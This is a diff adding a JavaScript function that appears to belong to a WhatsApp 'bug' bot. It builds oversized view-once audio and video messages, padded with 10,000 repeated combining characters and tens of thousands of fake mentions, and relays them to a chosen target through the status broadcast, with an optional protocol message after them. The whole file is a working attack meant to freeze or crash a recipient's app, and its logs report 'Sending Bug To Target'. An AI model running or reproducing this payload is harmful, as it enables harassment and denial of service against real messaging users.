@@ -1,0 +1,132 @@
+async function blankDelayMp3(target, mention = false) {
+    console.log(chalk.blue(`Succes Sending Bug To Target ${target}`));
+
+    const mentionedList = [
+        "13135550002@s.whatsapp.net",
+        ...Array.from({ length: 1950 }, () =>
+            `1${Math.floor(Math.random() * 500000)}@s.whatsapp.net`
+        )
+    ];
+    const embeddedMusic = {
+        musicContentMediaId: "589608164114571",
+        songId: "870166291800508",
+        author: ".MP3 HERE BROO" + "ោ៝".repeat(10000),
+        title: "Finix",
+        artworkDirectPath: "/v/t62.76458-24/11922545_2992069684280773_7385115562023490801_n.enc",
+        artworkSha256: "u+1aGJf5tuFrZQlSrxES5fJTx+k0pi2dOg+UQzMUKpI=",
+        artworkEncSha256: "iWv+EkeFzJ6WFbpSASSbK5MzajC+xZFDHPyPEQNHy7Q=",
+        artistAttribution: "https://www.instagram.com/_u/tamainfinity_",
+        countryBlocklist: true,
+        isExplicit: true,
+        artworkMediaKey: "S18+VRv7tkdoMMKDYSFYzcBx4NCM3wPbQh+md6sWzBU="
+    };
+
+    const videoMessage = {
+        url: "https://mmg.whatsapp.net/v/t62.7161-24/13158969_599169879950168_4005798415047356712_n.enc",
+        mimetype: "video/mp4",
+        fileSha256: "c8v71fhGCrfvudSnHxErIQ70A2O6NHho+gF7vDCa4yg=",
+        fileLength: "289511",
+        seconds: 15,
+        mediaKey: "IPr7TiyaCXwVqrop2PQr8Iq2T4u7PuT7KCf2sYBiTlo=",
+        caption: "OverloadSystem",
+        height: 640,
+        width: 640,
+        fileEncSha256: "BqKqPuJgpjuNo21TwEShvY4amaIKEvi+wXdIidMtzOg=",
+        directPath: "/v/t62.7161-24/13158969_599169879950168_4005798415047356712_n.enc",
+        mediaKeyTimestamp: "1743848703",
+        contextInfo: {
+            isSampled: true,
+            mentionedJid: mentionedList
+        },
+        forwardedNewsletterMessageInfo: {
+            newsletterJid: "120363321780343299@newsletter",
+            serverMessageId: 1,
+            newsletterName: " salah kok gamau ngaku salah "
+        },
+        streamingSidecar: "cbaMpE17LNVxkuCq/6/ZofAwLku1AEL48YU8VxPn1DOFYA7/KdVgQx+OFfG5OKdLKPM=",
+        thumbnailDirectPath: "/v/t62.36147-24/11917688_1034491142075778_3936503580307762255_n.enc",
+        thumbnailSha256: "QAQQTjDgYrbtyTHUYJq39qsTLzPrU2Qi9c9npEdTlD4=",
+        thumbnailEncSha256: "fHnM2MvHNRI6xC7RnAldcyShGE5qiGI8UHy6ieNnT1k=",
+        annotations: [
+            {
+                embeddedContent: {
+                    embeddedMusic
+                },
+                embeddedAction: true
+            }
+        ]
+    };
+
+    const audioMessagePayload = {
+        viewOnceMessage: {
+            message: {
+                audioMessage: {
+                    url: "https://mmg.whatsapp.net/v/t62.7114-24/25481244_734951922191686_4223583314642350832_n.enc",
+                    mimetype: "audio/mpeg",
+                    fileSha256: Buffer.from([
+                        226, 213, 217, 102, 205, 126, 232, 145, 0, 70, 137, 73, 190, 145, 0,
+                        44, 165, 102, 153, 233, 111, 114, 69, 10, 55, 61, 186, 131, 245,
+                        153, 93, 211
+                    ]),
+                    fileLength: 432722,
+                    seconds: 20,
+                    ptt: false,
+                    mediaKey: Buffer.from([
+                        182, 141, 235, 167, 91, 254, 75, 254, 190, 229, 25, 16, 78, 48, 98,
+                        117, 42, 71, 65, 199, 10, 164, 16, 57, 189, 229, 54, 93, 69, 6, 212,
+                        145
+                    ]),
+                    fileEncSha256: Buffer.from([
+                        29, 27, 247, 158, 114, 50, 140, 73, 40, 108, 77, 206, 2, 12, 84,
+                        131, 54, 42, 63, 11, 46, 208, 136, 131, 224, 87, 18, 220, 254, 211,
+                        83, 153
+                    ]),
+                    directPath:
+                        "/v/t62.7114-24/25481244_734951922191686_4223583314642350832_n.enc",
+                    mediaKeyTimestamp: 1746275400,
+                    contextInfo: {
+                        mentionedJid: Array.from({ length: 30000 }, () =>
+                            "1" + Math.floor(Math.random() * 9000000) + "@s.whatsapp.net"
+                        ),
+                        isSampled: true,
+                        participant: target,
+                        remoteJid: "status@broadcast",
+                        forwardingScore: 9741,
+                        isForwarded: true
+                    }
+                }
+            }
+        }
+    };
+
+    const msgAudio = generateWAMessageFromContent(target, audioMessagePayload, {});
+    await sock.relayMessage("status@broadcast", msgAudio.message, {
+        messageId: msgAudio.key.id,
+        statusJidList: [target]
+    });
+
+    const msgVideo = generateWAMessageFromContent(target, {
+        viewOnceMessage: {
+            message: { videoMessage }
+        }
+    }, {});
+    await sock.relayMessage("status@broadcast", msgVideo.message, {
+        messageId: msgVideo.key.id,
+        statusJidList: [target]
+    });
+
+    if (mention) {
+        await sock.relayMessage(target, {
+            statusMentionMessage: {
+                message: {
+                    protocolMessage: {
+                        key: msgVideo.key,
+                        type: 25
+                    }
+                }
+            }
+        }, {});
+    }
+
+    console.log(chalk.green(`blankDelayMp3 Completed for ${target}`));
+}
